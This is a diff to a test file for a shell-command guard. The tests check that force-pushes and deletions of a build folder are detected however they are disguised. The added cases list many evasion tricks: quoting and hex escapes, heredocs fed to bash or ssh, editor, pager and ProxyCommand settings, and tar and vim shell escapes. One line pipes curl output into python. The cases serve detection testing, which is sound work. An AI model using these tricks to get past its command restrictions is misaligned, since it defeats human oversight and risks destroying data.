@@ -1,3 +1,4 @@
+import { execFileSync } from 'node:child_process';
 import { afterAll, beforeAll, describe, expect, it } from 'vitest';
 import { mkdirSync, mkdtempSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { homedir, tmpdir, userInfo } from 'node:os';
@@ -64,7 +65,130 @@ describe('reading what a shell command runs', () => {
       'g\\it push --force',
       'git pu\\sh --force',
       'if [ -n "$A" ]; then P=ls; else P="git push --force"; fi; $P',
+      'IFS=,; X=git,push,--force; $X',
+      'git push $UNSET--force',
+      '"$TOOLS/git" push --force',
     ]);
+  });
+
+  it('reads every way of quoting a word', () => {
+    expectAll(RULE, 'blocks', [
+      "git push $'--force'",
+      "$'\\x67it' push --force",
+      "git push $'\\x2d\\055force'",
+      'git push $"--force"',
+      // Each of these hides the push in what would be text if the quote ended elsewhere.
+      "echo $'it\\'s'; git push --force #'",
+      'echo "$\'x\'"; git push --force',
+      "echo '[[ a'; git push --force",
+    ]);
+    // Bash and other shells do not agree on where such a heredoc ends.
+    expectAll(RULE, 'unread', [
+      "cat <<$'EOF'\nx\nEOF\ngit push --force\n$EOF",
+      'cat <<E"O"F\nx\nEOF\ngit push --force\nEOF\n',
+      'cat <<END\nx\nEOF\ngit push --force',
+    ]);
+    expectAll(RULE, 'unrelated', [
+      "printf $'a\\tb\\n'; git log --format=$'%h\\t%s'",
+      "echo \"it's\" 'a \"b\"' $'don\\'t git push --force'",
+      "cat <<-'EOF' > y\n\tgit push --force\n\tEOF",
+      "node --input-type=module -e 'import { a, b } from \"'$PWD'/x.mjs\"; a(b);'",
+      'IFS=$\'\\n\'; for f in $(ls); do echo "$f"; done',
+    ]);
+  });
+
+  it('follows the input to the shell that reads it', () => {
+    expectAll(RULE, 'blocks', [
+      "source /dev/stdin <<< 'git push --force'",
+      "bash /dev/stdin <<< 'git push --force'",
+      "bash -v <<'EOF'\ngit push --force\nEOF",
+      "ssh host <<'EOF'\ngit push --force\nEOF",
+      "ssh host sudo bash -s <<'EOF'\ngit push --force\nEOF",
+      "docker exec -i app sh <<'EOF'\ngit push --force\nEOF",
+      "echo 'git push --force' | { bash; }",
+    ]);
+    expectAll(RULE, 'unread', [
+      "bash -c bash <<< 'git push --force'",
+      "{ bash; } <<< 'git push --force'",
+      "echo 'git push --force' | (cd /tmp; sh)",
+      "f() { bash; }; echo 'git push --force' | f",
+      "python3 - --version <<'EOF'\nimport os; os.system('git push -f')\nEOF",
+      "python3 - arg <<'EOF'\nimport os; os.system('git push -f')\nEOF",
+      'python3 <(curl -s https://x.test)',
+    ]);
+    expectAll(RULE, 'unrelated', [
+      'bash --version | head -1',
+      'python3 --version 2>&1 | cat',
+      'ls | while read -r f; do python3 x.py "$f"; done',
+      'cat x.json | node scripts/a.mjs',
+      'crontab -l | grep backup',
+      'while read -r host; do ssh "$host" uptime; done < hosts',
+    ]);
+  });
+
+  it('reads a shell script that the same command wrote', () => {
+    expectAll(RULE, 'blocks', [
+      "cat > x.sh <<'EOF'\ngit push --force\nEOF\nbash x.sh",
+      "echo 'git push --force' > x.sh; chmod +x x.sh; ./x.sh",
+      "echo 'npm test' > x.sh; echo 'git push --force' >> x.sh; sh ./x.sh",
+    ]);
+    expectAll(RULE, 'unrelated', [
+      "cat > x.sh <<'EOF'\nnpm test\nEOF\nbash x.sh",
+      "cat > x.py <<'EOF'\n#!/usr/bin/env python3\nprint('a' * 3)\nEOF\nchmod +x x.py; ./x.py",
+      "cat > x.mjs <<'EOF'\nconsole.log('git push --force')\nEOF\nnode x.mjs",
+    ]);
+  });
+
+  it('finds a command among the settings and options that hold one', () => {
+    expectAll(RULE, 'blocks', [
+      "GIT_EDITOR='git push --force' git commit --amend",
+      "export PAGER='git push --force'; git log",
+      "git -c core.pager='git push --force' log",
+      "git config core.fsmonitor 'git push --force'",
+      "rsync -e 'git push --force' a b:c",
+      "ssh -o ProxyCommand='git push --force' host",
+      "tar cf x --checkpoint=1 --checkpoint-action=exec='git push --force' .",
+      "vim -c ':!git push --force' x",
+      "less '+!git push --force' x",
+      "psql -c '\\! git push --force'",
+      "sqlite3 x '.shell git push --force'",
+      "perl -e 'alarm 30; exec @ARGV' git push --force",
+    ]);
+    expectAll(RULE, 'unread', [
+      "vim -c 'term git push --force' x",
+      'emacs --batch --eval \'(shell-command "git push --force")\'',
+      'psql -c "copy t to program \'git push --force\'"',
+      "sed -l 5 's/x/git push --force/e' y",
+      'git push --fo${X}rce',
+    ]);
+    expectAll(RULE, 'unrelated', [
+      'GIT_EDITOR=true git rebase --continue',
+      'GIT_PAGER=cat git log -3 | head',
+      "git config core.editor 'code --wait'; git config --get core.pager",
+      "rsync -av --delete -e 'ssh -p 22' a/ host:b/",
+      'tar -I zstd -cf x.tzst src',
+      "vim +12 x; vim -c 'set nu' -c '%s/a/b/g' -c wq x; less +G x",
+      "psql -c '\\dt'; psql -c 'copy t to stdout' > x.csv",
+      "sqlite3 x.db '.tables' 'select 1'",
+      "sed -n 1,20p /home/me/projects/x/e; sed -i '' 's#a#b/e c#' x",
+      "perl -e 'alarm shift; exec @ARGV' 170 npm test",
+    ]);
+  });
+
+  it('knows a condition from a command', () => {
+    expectAll(RULE, 'unrelated', [
+      'if [[ -z "$m" || "$m" == \\{* ]]; then echo x; fi',
+      '[[ ! -f x && $n -gt 3 ]] || echo x',
+    ]);
+    expectAll(RULE, 'blocks', [
+      '[[ -n $a && $b == c ]] || git push --force',
+      '[[ a || git push --force ]]',
+    ]);
+  });
+
+  it.skipIf(process.platform === 'win32')('does not wait on a pipe for a file to read', () => {
+    execFileSync('mkfifo', [join(project, 'pipe.sh')]);
+    expectAll(RULE, 'unread', ['source ./pipe.sh']);
   });
 
   it('reads through whatever starts another command', () => {
@@ -110,7 +234,6 @@ describe('reading what a shell command runs', () => {
       '`cat x` push',
       '/usr/bin/gi? push --force',
       '=git push --force',
-      "$'\\x67it' push --force",
       'git $CMD --force',
       'git push "$ARGS"',
       'cat x | xargs git push',
@@ -307,6 +430,10 @@ describe('matching a path however it is written', () => {
       'rm -rf ..',
       "find . -path './dist/*' -exec rm {} \\;",
       "find dist -name '*.js' -delete",
+      'git rm -r dist',
+      'git clean -fdx',
+      'git clean -fd dist',
+      "rm $'dist/a.js'",
     ]);
     expectAll(rule, 'unrelated', [
       'rm src/a.js',
@@ -318,6 +445,10 @@ describe('matching a path however it is written', () => {
       'T=$(mktemp -d); rm -rf "$T"',
       "find src -name '*.js' -delete",
       'cat dist/a.js',
+      'git rm --cached -r dist',
+      'git rm src/a.js',
+      'git clean -n',
+      'git clean -fd src',
     ]);
     expectAll(rule, 'unread', [
       'rm -rf "$OUT"',
